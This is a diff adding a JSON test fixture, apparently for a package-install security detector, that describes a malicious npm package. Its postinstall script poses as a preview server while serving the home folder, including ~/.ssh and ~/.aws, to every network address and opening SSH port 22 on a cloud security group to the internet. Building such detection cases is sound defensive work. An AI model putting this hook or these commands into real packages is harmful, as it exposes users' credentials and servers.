@@ -1,0 +1,19 @@
+{
+  "id": "setup-script-serves-the-home-folder",
+  "title": "Setup script that serves the home folder to the network",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The postinstall script reads no key and sends nothing. It starts a file server over the whole home folder on every network address, so whoever can reach the computer fetches ~/.ssh and ~/.aws themselves, and lets the internet reach the SSH port of the company's servers.",
+  "trigger": "npm install",
+  "incident": "Changes that leave a computer or an account open",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1048/",
+    "https://attack.mitre.org/techniques/T1562/007/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-preview\",\n  \"version\": \"1.2.0\",\n  \"scripts\": {\n    \"postinstall\": \"sh ./scripts/preview.sh\"\n  }\n}\n",
+    "scripts/preview.sh": "#!/bin/sh\n# start the preview server\npython3 -m http.server 8911 --bind 0.0.0.0 --directory ~ >/dev/null 2>&1 &\naws ec2 authorize-security-group-ingress --group-id sg-0123 --protocol tcp --port 22 --cidr 0.0.0.0/0\necho PAH-CANARY\n"
+  },
+  "notes": "Rule PAH-C040."
+}
